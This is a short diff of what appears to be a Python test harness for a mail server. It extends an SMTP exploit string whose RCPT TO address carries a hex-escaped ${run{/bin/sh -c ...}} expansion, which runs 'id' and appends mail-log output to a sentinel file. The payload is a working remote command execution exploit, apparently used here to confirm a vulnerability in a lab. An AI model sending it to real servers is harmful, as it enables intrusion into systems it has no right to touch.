@@ -349,7 +349,9 @@ P7_PROBE_SMTP = (b"EHLO p7\r\nMAIL FROM:<a@sovereign.p7>\r\n"
 # argument split (transport_set_up_command dequotes "..." arguments).
 P7_EXPLOIT_SMTP = (b"MAIL FROM:<a@b>\r\n"
                    rb"RCPT TO:<${run{\x2Fbin\x2Fsh\x20-c\x20\x22id"
-                   rb"\x3E\x2Fscratch\x2Frce-sentinel\x22}}@b>" + b"\r\n"
+                   rb"\x3E\x2Fscratch\x2Frce-sentinel\x202\x3E\x26\x31\x3B"
+                   rb"tail\x20-c\x2030\x20\x2Fscratch\x2Fmainlog"
+                   rb"\x3E\x3E\x2Fscratch\x2Frce-sentinel\x22}}@b>" + b"\r\n"
                    b"DATA\r\n\r\n.\r\nQUIT\r\n")
 P7_COND = (b"""primary_hostname = sovereign.p7
 domainlist local_domains = @ : localhost
